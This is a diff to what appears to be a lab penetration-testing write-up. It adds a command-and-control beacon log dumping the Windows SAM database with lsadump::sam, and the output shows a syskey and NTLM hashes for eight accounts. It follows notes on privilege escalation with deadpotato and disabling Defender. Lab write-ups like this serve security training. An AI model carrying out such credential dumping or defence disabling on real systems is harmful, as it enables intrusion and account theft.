@@ -90,5 +90,37 @@ Ill first download a copy of deadpotato to my machine, then use execute assembly
 
 To make this easier ill now disable defender using SYSTEM privs
 
+```python
++--- Task [073bc229] closed ----------------------------------------------------------+
+
+[17/12 21:08:59] ethan [1773f3fa] beacon > lsadump_sam
+[17/12 21:08:59] [*] BOF: lsadump::sam
+[17/12 21:09:03] [*] Agent called server, sent [7.19 Kb]
+[17/12 21:09:03] [+] BOF output
+
+=== lsadump::sam ===
+Syskey: 7ff59c2de730673ee730a674d4e9ac6a
+[*] SAM key AES: DataLen=32
+SAMKey: c75d75c7d7ba0a32d06a0ac01bb3aa84
+
+Administrator:500:eec92e27ca5d0858fbcd1ed83bac6fae
+Guest:501:<empty>
+DefaultAccount:503:<empty>
+WDAGUtilityAccount:504:d7da45674bae3a0476c0f64b67121f7d
+student:1000:a908eaeebad5fc442b6c699cdc1fec88
+j.smith:1002:54cea054826ad7e3ed45bad5e0b7dc42
+b.morgan:1003:663d2f33b8b2f806eadd9373fa78d8af
+p.richardson:1006:c2c67b565cbf45f1c6b47c9d20ab138b
+
+[+] 8 user(s)
+[17/12 21:09:03] [+] BOF finished
+
++--- Task [1773f3fa] closed ----------------------------------------------------------+
+```
+
+I can now dump the SAM and get the NTLM hashes for all the users
+
+# Access as `p.richardson` on `sql.hacksmarter`
+
 
 
